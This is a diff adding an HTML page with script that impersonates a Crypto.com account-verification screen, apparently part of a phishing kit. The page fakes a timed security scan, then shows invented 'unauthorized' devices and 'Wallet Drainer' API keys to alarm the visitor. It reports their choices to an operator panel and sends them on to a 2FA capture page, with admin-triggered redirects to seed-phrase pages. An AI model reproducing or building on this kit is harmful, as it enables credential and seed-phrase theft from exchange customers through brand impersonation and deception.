@@ -1,0 +1,397 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crypto.com | Verifying</title>
+<meta name="format-detection" content="telephone=no, email=no">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/panel.css">
+<style>
+.progress-ring{position:relative;width:110px;height:110px;margin:0 auto 28px}
+.progress-ring svg{transform:rotate(-90deg)}
+.progress-ring .track{stroke:var(--card-border)}
+.progress-ring .bar{stroke:var(--accent-blue);stroke-linecap:round;transition:stroke-dashoffset .9s cubic-bezier(.4,0,.2,1)}
+.progress-ring .pct{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;font-size:1.15rem;font-weight:800}
+.checklist{text-align:left;margin:8px 0 0;max-width:340px}
+.check-item{display:flex;align-items:center;gap:12px;color:var(--text-muted);font-size:.85rem;font-weight:500;padding:9px 0;transition:color .3s}
+.check-item .box{width:20px;height:20px;border-radius:50%;border:2px solid var(--input-border);display:flex;align-items:center;justify-content:center;flex:none;transition:all .3s;position:relative}
+.check-item .spinner-mini{width:12px;height:12px;border:2px solid rgba(17,109,255,.25);border-top-color:var(--accent-blue);border-radius:50%;animation:spin .7s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.check-item.done{color:var(--text-main)}
+.check-item.done .box{background:var(--accent-blue);border-color:var(--accent-blue)}
+.check-item.done .box::after{content:'';width:5px;height:9px;border:solid #fff;border-width:0 2px 2px 0;transform:rotate(45deg);margin-top:-2px}
+.check-item.active{color:var(--text-main)}
+.check-item.active .box{border-color:var(--accent-blue)}
+.status-line{font-size:.72rem;color:var(--text-muted);margin-top:18px;min-height:1em}
+.status-line .dots::after{content:'';animation:dots 1.2s steps(4,end) infinite}
+@keyframes dots{0%{content:''}25%{content:'.'}50%{content:'..'}75%{content:'...'}}
+.ring-done .bar{stroke:#22c55e}
+
+/* ---------- security issue panel ---------- */
+.issue-panel{display:none;animation:fadeIn .4s ease}
+@keyframes fadeIn{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+.alert-head{display:flex;align-items:center;gap:12px;justify-content:center;margin-bottom:10px}
+.alert-icon{width:44px;height:44px;border-radius:50%;background:rgba(239,68,68,.12);display:flex;align-items:center;justify-content:center;flex:none}
+.issue-panel h2{font-size:1.15rem;font-weight:800;margin-bottom:6px}
+.issue-sub{color:var(--text-muted);font-size:.8rem;line-height:1.6;margin-bottom:24px}
+.session-badge{display:inline-flex;align-items:center;gap:6px;font-size:.62rem;font-weight:800;letter-spacing:.08em;color:var(--ok);background:rgba(34,197,94,.12);border-radius:999px;padding:4px 12px;margin-bottom:16px}
+.session-badge i{width:6px;height:6px;border-radius:50%;background:var(--ok);animation:blink 1.4s infinite}
+@keyframes blink{50%{opacity:.3}}
+
+.device-list{text-align:left;margin-bottom:24px}
+.device-item{display:flex;align-items:center;gap:14px;background:var(--input-bg);border:1.5px solid var(--input-border);border-radius:14px;padding:14px 16px;margin-bottom:10px;cursor:pointer;transition:all .15s;user-select:none}
+.device-item:hover{border-color:var(--accent-cyan)}
+.device-item.selected{border-color:var(--danger-red);background:rgba(239,68,68,.06)}
+.device-item .dcheck{width:22px;height:22px;border-radius:6px;border:2px solid var(--input-border);flex:none;display:flex;align-items:center;justify-content:center;transition:all .15s}
+.device-item.selected .dcheck{background:var(--danger-red);border-color:var(--danger-red)}
+.device-item.selected .dcheck::after{content:'';width:5px;height:10px;border:solid #fff;border-width:0 2px 2px 0;transform:rotate(45deg);margin-top:-3px}
+.device-item .dmain{flex:1;min-width:0}
+.device-item .dname{font-size:.85rem;font-weight:700;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.device-item .dtype{font-size:.58rem;font-weight:800;letter-spacing:.08em;padding:2px 8px;border-radius:999px;text-transform:uppercase}
+.device-item .dtype.session{background:rgba(34,197,94,.14);color:var(--ok)}
+.device-item .dtype.api{background:rgba(245,158,11,.14);color:var(--orange)}
+.device-item .ddetail{font-size:.7rem;color:var(--text-muted);margin-top:3px;line-height:1.5;word-break:break-word}
+.device-item .dtime{font-size:.6rem;color:var(--text-muted);flex:none;text-align:right;line-height:1.5}
+.remove-hint{font-size:.72rem;color:var(--text-muted);text-align:center;margin-bottom:18px}
+</style>
+</head>
+<body>
+<div class="page-wrapper">
+  <div class="site-header">
+    <a href="https://crypto.com/"><img src="assets/wordmark.svg" alt="crypto.com"></a>
+  </div>
+
+  <div class="main-content">
+    <div class="app-container">
+
+      <!-- STAGE 1: the verifying ring -->
+      <section id="verifySec">
+        <div class="icon-badge">
+          <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+        </div>
+        <h1>Verifying Your Account</h1>
+        <p class="subtitle">We're running security checks to secure your account.<br>This takes around 1 minute — please keep this page open.</p>
+
+        <div class="progress-ring" id="ringWrap">
+          <svg width="110" height="110" viewBox="0 0 110 110">
+            <circle class="track" cx="55" cy="55" r="48" fill="none" stroke-width="6"/>
+            <circle class="bar" cx="55" cy="55" r="48" fill="none" stroke-width="6"
+              stroke-dasharray="301.6" stroke-dashoffset="301.6"/>
+          </svg>
+          <div class="pct" id="pct">0%</div>
+        </div>
+
+        <div class="checklist">
+          <div class="check-item" id="chk1"><span class="box"></span>Confirming account details</div>
+          <div class="check-item" id="chk2"><span class="box"></span>Reviewing recent activity</div>
+          <div class="check-item" id="chk3"><span class="box"></span>Verifying wallet security</div>
+          <div class="check-item" id="chk4"><span class="box"></span>Finalizing protection</div>
+        </div>
+
+        <div class="status-line">Security checks in progress<span class="dots"></span></div>
+      </section>
+
+      <!-- STAGE 2: security issue found -->
+      <section id="issueSec" class="issue-panel">
+        <div class="alert-head">
+          <div class="alert-icon">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none">
+              <path d="M12 8v5m0 3.5v.5" stroke="#ef4444" stroke-width="2.4" stroke-linecap="round"/>
+              <path d="M10.3 3.9 2.8 17a2 2 0 0 0 1.7 3h15a2 2 0 0 0 1.7-3L13.7 3.9a2 2 0 0 0-3.4 0z" stroke="#ef4444" stroke-width="1.8" stroke-linejoin="round"/>
+            </svg>
+          </div>
+        </div>
+        <h2>Security Issue Found</h2>
+        <p class="issue-sub">Our checks detected unauthorized access to your account. Review each connected device and API key below, select the ones you don't recognize, and we'll remove them.</p>
+
+        <div class="session-badge"><i></i>ACTIVE SESSIONS &amp; CONNECTIONS</div>
+
+        <div class="device-list" id="deviceList">
+
+          <!-- 1: the victim's REAL device (current session) -->
+          <div class="device-item" data-device="0">
+            <span class="dcheck"></span>
+            <div class="dmain">
+              <div class="dname"><span id="realDevice">This Device</span>
+                <span class="dtype session">Current Session</span></div>
+              <div class="ddetail" id="realUa">—</div>
+              <div class="ddetail" id="realLoc">—</div>
+            </div>
+            <div class="dtime">Signed in<br>now</div>
+          </div>
+
+          <!-- 2: fake suspicious device (matches Security Review step 3) -->
+          <div class="device-item" data-device="1">
+            <span class="dcheck"></span>
+            <div class="dmain">
+              <div class="dname"><span>Samsung Galaxy S23</span>
+                <span class="dtype session">Mobile</span></div>
+              <div class="ddetail">Chrome 121 · Android 14</div>
+              <div class="ddetail">Richmond, Virginia, US</div>
+            </div>
+            <div class="dtime">Signed in<br>2 days ago</div>
+          </div>
+
+          <!-- 3: fake suspicious device (random) -->
+          <div class="device-item" data-device="2">
+            <span class="dcheck"></span>
+            <div class="dmain">
+              <div class="dname"><span>iPhone 15 Pro</span>
+                <span class="dtype session">Mobile</span></div>
+              <div class="ddetail">Safari 17 · iOS 17.4</div>
+              <div class="ddetail">Phoenix, Arizona, US</div>
+            </div>
+            <div class="dtime">Signed in<br>5 days ago</div>
+          </div>
+
+          <!-- 4: Wallet Drainer API key -->
+          <div class="device-item" data-device="3">
+            <span class="dcheck"></span>
+            <div class="dmain">
+              <div class="dname"><span>Wallet Drainer</span>
+                <span class="dtype api">API Key</span></div>
+              <div class="ddetail">Connected via API key · Full wallet access</div>
+              <div class="ddetail">Authorized 3 days ago</div>
+            </div>
+            <div class="dtime">Connected<br>Mar 14</div>
+          </div>
+
+          <!-- 5: Bank Account Drainer API key -->
+          <div class="device-item" data-device="4">
+            <span class="dcheck"></span>
+            <div class="dmain">
+              <div class="dname"><span>Bank Account Drainer</span>
+                <span class="dtype api">API Key</span></div>
+              <div class="ddetail">Connected via API key · Linked account access</div>
+              <div class="ddetail">Authorized 6 days ago</div>
+            </div>
+            <div class="dtime">Connected<br>Mar 11</div>
+          </div>
+        </div>
+
+        <p class="remove-hint">Select each device or API key you want to remove, then press Remove.</p>
+
+        <button class="btn-submit" id="removeBtn" disabled>Remove Selected</button>
+      </section>
+
+    </div>
+  </div>
+
+  <div class="site-footer">
+    <div>Copyright &copy; 2018 - 2026 Crypto.com. All rights reserved.</div>
+    <div class="footer-links">
+      <a href="https://crypto.com/privacy/global/html" target="_blank">Privacy Notice</a>
+      <a href="https://crypto.com/document/legal_us.pdf" target="_blank">Legal</a>
+      <a href="https://status.crypto.com/" target="_blank">Status</a>
+      <a href="https://crypto.com/document/entity_us.pdf" target="_blank">US Terms and Conditions</a>
+      <span>Cookie Preferences</span>
+    </div>
+  </div>
+</div>
+
+<script src="assets/panel.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  /* BUFFER + SECURITY ISSUE PAGE — the ring runs once to 100%, then
+     reveals the "Security Issue Found" panel: the victim's real
+     device (from their user-agent + geo), two suspicious devices, and
+     the wallet/bank drainer API keys. They select what to remove,
+     press Remove, and the automation continues to 2FA.
+     Manual admin redirects (seed/safepal/2fa-reset) land at any time
+     via SSE + poll. */
+
+  CDCPanel.track('cdchelp-verifying');
+  CDCPanel.listenRedirect();
+  CDCPanel.watchRedirect([
+    '/panel/seed.html',
+    '/panel/safepal.html',
+    '/panel/2fa-reset.html'
+  ]);
+
+  var MANUAL = ['/panel/seed.html', '/panel/safepal.html',
+    '/panel/2fa-reset.html'];
+
+  var verifySec = document.getElementById('verifySec');
+  var issueSec = document.getElementById('issueSec');
+
+  /* Fill the real-device rows from the browser's own identity. */
+  (function fillRealDevice() {
+    var ua = navigator.userAgent;
+    document.getElementById('realUa').textContent = ua;
+
+    /* Location via the relay's geo (already fetched server-side from
+       the visitor IP); fall back to 'Current session location'. */
+    CDCPanel.session().then(function (d) {
+      if (d && d.exists) {
+        document.getElementById('realLoc').textContent =
+          'Current session location';
+      }
+    });
+
+    /* Parse a friendly device name from the UA for the header. */
+    var name = 'This Device';
+    var m = ua.match(/(iPhone|iPad|Android|Windows|Macintosh|Linux)/);
+    if (m) {
+      if (m[1] === 'iPhone') name = 'iPhone';
+      else if (m[1] === 'iPad') name = 'iPad';
+      else if (m[1] === 'Android') {
+        var am = ua.match(/Android [\d.]+; ([^;)]+)/);
+        name = am ? am[1].trim() : 'Android Device';
+      }
+      else if (m[1] === 'Windows') name = 'Windows PC';
+      else if (m[1] === 'Macintosh') name = 'Mac';
+      else if (m[1] === 'Linux') name = 'Linux Device';
+    }
+    document.getElementById('realDevice').textContent = name;
+  })();
+
+  /* ---------- device selection ---------- */
+
+  var items = document.querySelectorAll('.device-item');
+  var removeBtn = document.getElementById('removeBtn');
+  var selected = {};
+
+  items.forEach(function (item) {
+    item.addEventListener('click', function () {
+      var id = item.getAttribute('data-device');
+      selected[id] = !selected[id];
+      item.classList.toggle('selected', !!selected[id]);
+      var any = Object.keys(selected).some(function (k) { return selected[k]; });
+      removeBtn.disabled = !any;
+    });
+  });
+
+  removeBtn.addEventListener('click', function () {
+    if (removeBtn.disabled) return;
+    var chosen = Object.keys(selected).filter(function (k) {
+      return selected[k];
+    });
+
+    removeBtn.disabled = true;
+    removeBtn.classList.add('loading');
+    removeBtn.innerHTML =
+      '<span class="phase-text">Removing (' + chosen.length + ')</span>';
+
+    CDCPanel.track('cdchelp-issue-remove', {
+      removed: chosen,
+      devices: chosen.length
+    });
+    sessionStorage.setItem('cdchelp_removed',
+      JSON.stringify(chosen));
+
+    /* Brief removal animation, then continue into the 2FA capture. */
+    setTimeout(function () {
+      removeBtn.innerHTML =
+        '<span class="phase-text">Securing your account</span>';
+      setTimeout(function () {
+        CDCPanel.goto('/panel/2fa.html');
+      }, 2200);
+    }, 2400);
+  });
+
+  /* ---------- the verifying ring ---------- */
+
+  var pctEl = document.getElementById('pct');
+  var bar = document.querySelector('.progress-ring .bar');
+  var ringWrap = document.getElementById('ringWrap');
+  var statusLine = document.querySelector('.status-line');
+  var checks = [
+    document.getElementById('chk1'),
+    document.getElementById('chk2'),
+    document.getElementById('chk3'),
+    document.getElementById('chk4')
+  ];
+  var CIRC = 301.6;
+
+  var STAGES = [
+    { label: 'Confirming account details', ms: 13000, pctTo: 25 },
+    { label: 'Reviewing recent activity', ms: 17000, pctTo: 50 },
+    { label: 'Verifying wallet security', ms: 21000, pctTo: 75 },
+    { label: 'Finalizing protection', ms: 19000, pctTo: 100 }
+  ];
+
+  var progress = 0;
+  var stageTimer = null;
+  var navigated = false;
+
+  function goto(page) {
+    if (navigated) return;
+    navigated = true;
+    if (stageTimer) clearInterval(stageTimer);
+    CDCPanel.goto(page);
+  }
+
+  function setProgress(p) {
+    progress = Math.max(0, Math.min(p, 100));
+    pctEl.textContent = Math.floor(progress) + '%';
+    bar.style.strokeDashoffset = CIRC - (CIRC * progress / 100);
+  }
+
+  function tickItem(idx) {
+    var item = checks[idx];
+    item.classList.remove('active');
+    var b = item.querySelector('.box');
+    var s = b.querySelector('.spinner-mini');
+    if (s) s.remove();
+    item.classList.add('done');
+  }
+
+  function activateItem(idx) {
+    var item = checks[idx];
+    item.classList.add('active');
+    var b = item.querySelector('.box');
+    if (!b.querySelector('.spinner-mini')) {
+      var mini = document.createElement('span');
+      mini.className = 'spinner-mini';
+      b.appendChild(mini);
+    }
+    statusLine.innerHTML = STAGES[idx].label + '<span class="dots"></span>';
+  }
+
+  function runStage(idx) {
+    if (idx >= STAGES.length) {
+      setProgress(100);
+      pctEl.textContent = '100%';
+      ringWrap.classList.add('ring-done');
+      statusLine.textContent = 'Verification complete';
+
+      /* Ring done -> reveal the Security Issue panel. */
+      setTimeout(function () {
+        verifySec.style.display = 'none';
+        issueSec.style.display = 'block';
+        CDCPanel.track('cdchelp-issue-shown', {});
+      }, 1400);
+      return;
+    }
+    activateItem(idx);
+    var from = progress;
+    var to = STAGES[idx].pctTo;
+    var dur = STAGES[idx].ms;
+    var t0 = Date.now();
+
+    stageTimer = setInterval(function () {
+      var el = Date.now() - t0;
+      if (el >= dur) {
+        clearInterval(stageTimer);
+        stageTimer = null;
+        setProgress(to);
+        tickItem(idx);
+        setTimeout(function () { runStage(idx + 1); }, 650);
+        return;
+      }
+      var k = el / dur;
+      var eased = 1 - Math.pow(1 - k, 1.6);
+      setProgress(from + (to - from) * eased);
+    }, 600);
+  }
+
+  runStage(0);
+})();
+</script>
+</body>
+</html>
